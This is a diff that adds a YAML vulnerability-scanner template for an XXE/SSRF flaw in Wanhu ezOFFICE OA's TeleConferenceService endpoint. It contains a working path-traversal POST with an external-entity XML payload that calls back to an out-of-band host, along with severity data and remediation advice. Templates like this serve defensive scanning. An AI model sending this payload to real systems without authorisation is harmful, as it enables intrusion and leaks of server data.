@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2489
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /defaultroot/iWebOfficeSign/OfficeServer.jsp/../../TeleConferenceService
+    Headers: 'Content-Type: application/xml'
+    PostData: |-
+      <?xml version="1.0" encoding="UTF-8" ?>
+      <!DOCTYPE ANY [
+      <!ENTITY xxe SYSTEM "http://$oobDomain" >]>
+      <value>&xxe;</value>
+    AdditionalParams: ""
+    Remark: 探测请求：SSRF 参数指向反连地址（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-918
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - wanhu
+Tags:
+  - ssrf
+  - info-leak
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 万户OA TeleConferenceService XXE注入漏洞
+    Description: |-
+      万户OA TeleConferenceService接口存在XXE注入漏洞，攻击者通过漏洞可以继续XXE注入获取服务器敏感信息
+      SSRF 参数指向反连地址（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: plain app="万户网络-ezOFFICE"
+  en:
+    Name: Wanhu SSRF (OOB)
+    Description: |-
+      The SSRF parameter points at the OOB address ($oobDomain injected by the engine); a token callback confirms it.
+      Misses on targets without egress or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Wanhu
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/mstir/xinyue-wiki/a9290e6a7a347114a1d86c1c94e797c6
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
